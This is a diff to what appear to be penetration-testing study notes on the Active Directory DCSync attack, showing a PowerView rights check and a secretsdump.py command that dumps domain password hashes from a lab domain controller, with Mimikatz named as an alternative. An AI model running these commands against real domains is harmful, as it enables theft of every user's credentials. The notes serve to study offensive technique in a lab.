@@ -10,7 +10,7 @@
 
 ### DCSync
 
-notes
+
 
 DCSync = abuse the Directory Replication Service Remote Protocol to mimic a DC and request password hashes for any domain user.
 
@@ -28,7 +28,7 @@ Tools: `Mimikatz lsadump::dcsync`, `Invoke-DCSync`, `secretsdump.py`.
 
 ### Verifying Replication Rights
 
-notes
+
 
 ```diff
 + PS> Get-DomainUser -Identity adunn | select samaccountname,objectsid,memberof,useraccountcontrol | fl
@@ -51,7 +51,7 @@ Confirm via PowerView:
 
 ### Attack with secretsdump.py (Linux)
 
-notes
+
 
 ```diff
 + $ secretsdump.py -outputfile inlanefreight_hashes -just-dc INLANEFREIGHT/adunn@172.16.5.5
@@ -83,7 +83,7 @@ Reversible encryption ≠ cleartext storage — RC4 encrypted with the SYSKEY. D
 
 ### Attack with Mimikatz (Windows)
 
-notes
+
 
 Mimikatz must run as the user holding replication rights — use `runas /netonly`:
 
